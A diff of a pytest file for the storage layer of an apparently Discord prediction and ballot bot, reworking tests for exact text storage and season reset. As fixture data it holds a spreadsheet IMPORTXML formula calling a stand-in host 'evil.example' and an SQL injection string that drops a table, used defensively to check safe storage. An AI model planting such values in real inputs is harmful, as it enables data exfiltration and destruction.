@@ -8,6 +8,7 @@ import pytest
 
 import storage
 from conftest import Env
+from fakes import leftover_ballot
 
 
 def run(coro):
@@ -37,8 +38,9 @@ def test_discord_ids_and_odd_text_are_stored_exactly(env):
     p = storage.get_prediction("week-1", str(big))
     assert p["user_id"] == str(big) and p["message_id"] == str(big + 1)
     evil = '=IMPORTXML("http://evil.example","//a")'
-    storage.set_ballot_picks("week-1", "1", "u", {"Anime": evil, "Quote": "it's \"fine\"; DROP TABLE weeks;--"})
-    assert {p["guess"] for p in storage.get_ballot_picks("week-1", "1")} == {evil, "it's \"fine\"; DROP TABLE weeks;--"}
+    odd = [evil, "it's \"fine\"; DROP TABLE weeks;--"]
+    storage.upsert_prediction("week-1", "1", "u", odd, 1)
+    assert storage.prediction_ranks(storage.get_prediction("week-1", "1"))[:2] == odd
     assert storage.list_weeks() == [] and storage._db().execute("SELECT COUNT(*) FROM weeks").fetchone()[0] == 0
 
 
@@ -123,9 +125,9 @@ def test_reset_clears_the_season_but_keeps_channels_and_templates(env):
     storage.upsert_prediction("week-1", "1", "u", ["T0"] * 10, 9)
     storage.save_result("week-1", ["T0"] * 10)
     storage.replace_scores("week-1", [{"user_id": "1", "username": "u", "points": 5, "breakdown": []}])
-    storage.create_ballot_event("week-2", "", [("Anime", 10)])
-    storage.set_ballot_picks("week-2", "1", "u", {"Anime": "x"})
-    storage.upsert_ballot_submission("week-2", "1", "u", 3)
+    leftover_ballot("week-2")
+    storage._db().execute("INSERT INTO ballot_picks VALUES ('week-2', '1', 'u', 'Anime', 'x')")
+    storage._db().execute("INSERT INTO ballot_submissions VALUES ('week-2', '1', 'u', '3', '')")
     storage.reset_season()
     assert storage.data_summary() == {"weeks": 0, "submissions": 0, "titles": 0, "scored_rows": 0}
     for table in storage.SEASON_TABLES:
